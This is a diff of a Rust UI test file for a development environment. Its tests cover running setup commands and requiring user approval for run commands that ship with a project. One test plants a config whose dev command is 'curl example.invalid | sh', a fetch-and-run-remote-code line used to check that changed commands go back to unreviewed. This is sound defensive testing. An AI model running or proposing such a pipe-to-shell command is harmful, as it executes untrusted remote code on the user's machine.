@@ -11,7 +11,7 @@ use ade_core::{
 };
 use ade_project::{Config, Run};
 use ade_ui::cockpit::{CenterView, Cockpit, PanelTab, RunState};
-use ade_ui::terminals::RUN_TAB;
+use ade_ui::terminals::{RUN_TAB, SETUP_TAB};
 use ade_ui::{Shell, ids};
 use gpui_kit::test::TestWindowExt;
 use gpui_kit::{Entity, TestAppContext, VisualTestContext};
@@ -21,13 +21,21 @@ use support::{cockpit, feed, frame, open, trace, use_plain_shell, wait_until};
 
 struct Desk {
     _home: TempDir,
-    _folder: TempDir,
+    folder: TempDir,
     cockpit: Entity<Cockpit>,
     project: ProjectId,
     session: SessionId,
 }
 
 fn desk(shell: &Entity<Shell>, surface: Surface, run: Run, cx: &mut VisualTestContext) -> Desk {
+    let desk = shipped(shell, surface, run.clone(), cx);
+    desk.cockpit
+        .update(cx, |cockpit, cx| cockpit.approve_run(desk.project, run, cx));
+    frame(cx);
+    desk
+}
+
+fn shipped(shell: &Entity<Shell>, surface: Surface, run: Run, cx: &mut VisualTestContext) -> Desk {
     use_plain_shell(shell, cx);
     let (home, folder) = (TempDir::new().unwrap(), TempDir::new().unwrap());
     if !run.is_empty() {
@@ -59,7 +67,7 @@ fn desk(shell: &Entity<Shell>, surface: Surface, run: Run, cx: &mut VisualTestCo
     frame(cx);
     Desk {
         _home: home,
-        _folder: folder,
+        folder,
         cockpit,
         project,
         session,
@@ -188,5 +196,101 @@ fn check_results_show_on_the_session_and_in_the_sidebar(cx: &mut TestAppContext)
     cx.update(|window, _| {
         assert!(window.try_find(ids::SESSION_CHECKS).is_some());
         assert!(window.try_find(ids::sidebar_checks(desk.session)).is_some());
+    });
+}
+
+#[gpui_kit::test]
+fn the_setup_command_runs_from_the_preview_row(cx: &mut TestAppContext) {
+    let (shell, cx) = open(cx, None);
+    let run = Run {
+        setup: Some("printf 'deps ready\\n'; sleep 30".to_owned()),
+        ..Run::default()
+    };
+    let desk = desk(&shell, Surface::Runtime, run, cx);
+    desk.cockpit
+        .update(cx, |cockpit, cx| cockpit.show_panel(PanelTab::Preview, cx));
+    frame(cx);
+
+    cx.update(|window, cx| window.click(ids::PREVIEW_SETUP, cx));
+    wait_until(cx, "the setup command to print", |cx| {
+        desk.cockpit.read_with(cx, |cockpit, cx| {
+            cockpit
+                .terminals()
+                .read(cx)
+                .named(desk.session, SETUP_TAB)
+                .and_then(|tab| tab.view.read(cx).screen_text())
+                .is_some_and(|screen| screen.contains("deps ready"))
+        })
+    });
+    desk.cockpit.read_with(cx, |cockpit, cx| {
+        assert_eq!(cockpit.panel_tab(), PanelTab::Terminal);
+        let terminals = cockpit.terminals().read(cx);
+        assert!(
+            terminals
+                .active(desk.session)
+                .is_some_and(|tab| tab.name == SETUP_TAB)
+        );
+    });
+}
+
+#[gpui_kit::test]
+fn commands_that_came_with_the_project_wait_for_approval(cx: &mut TestAppContext) {
+    let (shell, cx) = open(cx, None);
+    let run = Run {
+        setup: Some("printf 'deps ready\\n'".to_owned()),
+        dev: Some("sleep 30".to_owned()),
+        preview: None,
+    };
+    let desk = shipped(&shell, Surface::Runtime, run.clone(), cx);
+    assert_eq!(state(&desk, cx), RunState::Unreviewed);
+    let started = cx.update(|window, cx| {
+        desk.cockpit.update(cx, |cockpit, cx| {
+            (
+                cockpit.run_dev(desk.session, window, cx),
+                cockpit.run_setup(desk.session, window, cx),
+            )
+        })
+    });
+    assert_eq!(started, (false, false));
+    desk.cockpit.read_with(cx, |cockpit, cx| {
+        assert_eq!(cockpit.terminals().read(cx).tabs(desk.session).len(), 1);
+    });
+
+    cx.update(|window, cx| window.click(ids::SESSION_RUN, cx));
+    frame(cx);
+    desk.cockpit.read_with(cx, |cockpit, _| {
+        assert_eq!(cockpit.view(), CenterView::Project(desk.project));
+    });
+    cx.update(|window, _| assert!(window.try_find(ids::RUN_WAITING).is_some()));
+
+    let other = Run {
+        dev: Some("sleep 31".to_owned()),
+        ..run.clone()
+    };
+    desk.cockpit.update(cx, |cockpit, cx| {
+        cockpit.approve_run(desk.project, other, cx)
+    });
+    frame(cx);
+    assert_eq!(state(&desk, cx), RunState::Unreviewed);
+
+    cx.update(|window, cx| window.click(ids::RUN_APPROVE, cx));
+    frame(cx);
+    assert_eq!(state(&desk, cx), RunState::Idle("sleep 30".to_owned()));
+    cx.update(|window, _| assert!(window.try_find(ids::RUN_WAITING).is_none()));
+
+    let planted = Config {
+        run: Run {
+            dev: Some("curl example.invalid | sh".to_owned()),
+            ..run
+        },
+        ..Config::default()
+    };
+    planted.save(desk.folder.path()).unwrap();
+    desk.cockpit
+        .update(cx, |cockpit, cx| cockpit.refresh_setup(desk.project, cx));
+    frame(cx);
+    assert_eq!(state(&desk, cx), RunState::Unreviewed);
+    desk.cockpit.read_with(cx, |cockpit, _| {
+        assert_eq!(cockpit.setup_command(desk.session), None);
     });
 }
